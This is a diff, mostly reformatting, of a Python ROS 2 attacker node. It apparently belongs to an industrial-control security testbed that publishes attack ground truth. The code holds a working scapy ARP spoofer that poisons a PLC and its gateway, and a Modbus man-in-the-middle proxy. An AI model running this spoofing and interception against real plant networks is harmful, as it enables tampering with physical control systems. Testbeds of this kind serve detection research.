@@ -36,13 +36,17 @@ class ArpSpoofer:
 
     def _packets(self):
         from scapy.all import ARP, getmacbyip
+
         victim_mac = getmacbyip(self.victim_ip)
         gateway_mac = getmacbyip(self.gateway_ip)
-        return (ARP(op=2, pdst=self.victim_ip, hwdst=victim_mac, psrc=self.gateway_ip),
-                ARP(op=2, pdst=self.gateway_ip, hwdst=gateway_mac, psrc=self.victim_ip))
+        return (
+            ARP(op=2, pdst=self.victim_ip, hwdst=victim_mac, psrc=self.gateway_ip),
+            ARP(op=2, pdst=self.gateway_ip, hwdst=gateway_mac, psrc=self.victim_ip),
+        )
 
     def run(self):
         from scapy.all import send
+
         to_victim, to_gateway = self._packets()
         while not self._stop.is_set():
             send(to_victim, iface=self.interface, verbose=False)
@@ -58,6 +62,7 @@ def _start_server(context, host, port):
 
     from pymodbus.datastore import ModbusServerContext
     from pymodbus.server import StartAsyncTcpServer
+
     try:
         server_context = ModbusServerContext(slaves=context, single=True)
     except TypeError:
@@ -74,39 +79,47 @@ def _start_server(context, host, port):
 class AttackerProxy(Node):
 
     def __init__(self):
-        super().__init__('attacker_proxy')
-        self.declare_parameter('scenario_file', '')
-        self.declare_parameter('plc_host', '10.203.10.20')
-        self.declare_parameter('plc_port', 502)
-        self.declare_parameter('listen_host', '0.0.0.0')
-        self.declare_parameter('listen_port', 502)
-        self.declare_parameter('scan_period', 0.01)
-        self.declare_parameter('mode', 'redirect')
-        self.declare_parameter('interface', 'eth0')
-        self.declare_parameter('gateway_ip', '10.203.10.10')
-        path = self.get_parameter('scenario_file').value
-        scenario = load_scenario(path) if path else {'attacks': []}
+        super().__init__("attacker_proxy")
+        self.declare_parameter("scenario_file", "")
+        self.declare_parameter("plc_host", "10.203.10.20")
+        self.declare_parameter("plc_port", 502)
+        self.declare_parameter("listen_host", "0.0.0.0")
+        self.declare_parameter("listen_port", 502)
+        self.declare_parameter("scan_period", 0.01)
+        self.declare_parameter("mode", "redirect")
+        self.declare_parameter("interface", "eth0")
+        self.declare_parameter("gateway_ip", "10.203.10.10")
+        path = self.get_parameter("scenario_file").value
+        scenario = load_scenario(path) if path else {"attacks": []}
         self._core = ProxyCore(attacker_from_scenario(scenario))
         self._downstream = ContextStore(new_context())
-        self._upstream = TcpStore(self.get_parameter('plc_host').value,
-                                  int(self.get_parameter('plc_port').value))
+        self._upstream = TcpStore(
+            self.get_parameter("plc_host").value, int(self.get_parameter("plc_port").value)
+        )
         self._upstream.connect()
-        self._truth_pub = self.create_publisher(AttackTruth, '/attack/truth', 10)
+        self._truth_pub = self.create_publisher(AttackTruth, "/attack/truth", 10)
         self._t0 = None
         self._arp = None
-        if self.get_parameter('mode').value == 'arp':
-            self._arp = ArpSpoofer(self.get_parameter('interface').value,
-                                   self.get_parameter('plc_host').value,
-                                   self.get_parameter('gateway_ip').value)
+        if self.get_parameter("mode").value == "arp":
+            self._arp = ArpSpoofer(
+                self.get_parameter("interface").value,
+                self.get_parameter("plc_host").value,
+                self.get_parameter("gateway_ip").value,
+            )
             threading.Thread(target=self._arp.run, daemon=True).start()
-            self.get_logger().warn('ARP mode: spoofing the control bridge (needs NET_ADMIN; '
-                                   'Docker Desktop/WSL2 may block it)')
-        self._server = _start_server(self._downstream.context,
-                                     self.get_parameter('listen_host').value,
-                                     int(self.get_parameter('listen_port').value))
-        self.create_timer(self.get_parameter('scan_period').value, self._tick)
+            self.get_logger().warn(
+                "ARP mode: spoofing the control bridge (needs NET_ADMIN; "
+                "Docker Desktop/WSL2 may block it)"
+            )
+        self._server = _start_server(
+            self._downstream.context,
+            self.get_parameter("listen_host").value,
+            int(self.get_parameter("listen_port").value),
+        )
+        self.create_timer(self.get_parameter("scan_period").value, self._tick)
         self.get_logger().info(
-            f"attacker proxy ({self.get_parameter('mode').value}) between the PLC and the gateway")
+            f"attacker proxy ({self.get_parameter('mode').value}) between the PLC and the gateway"
+        )
 
     def _tick(self):
         now = self.get_clock().now().nanoseconds * 1e-9
@@ -139,4 +152,3 @@ def main(args=None):
     stop = StopFlag()
     proxy = AttackerProxy()
     spin_until_shutdown(proxy, stop=stop)
-    
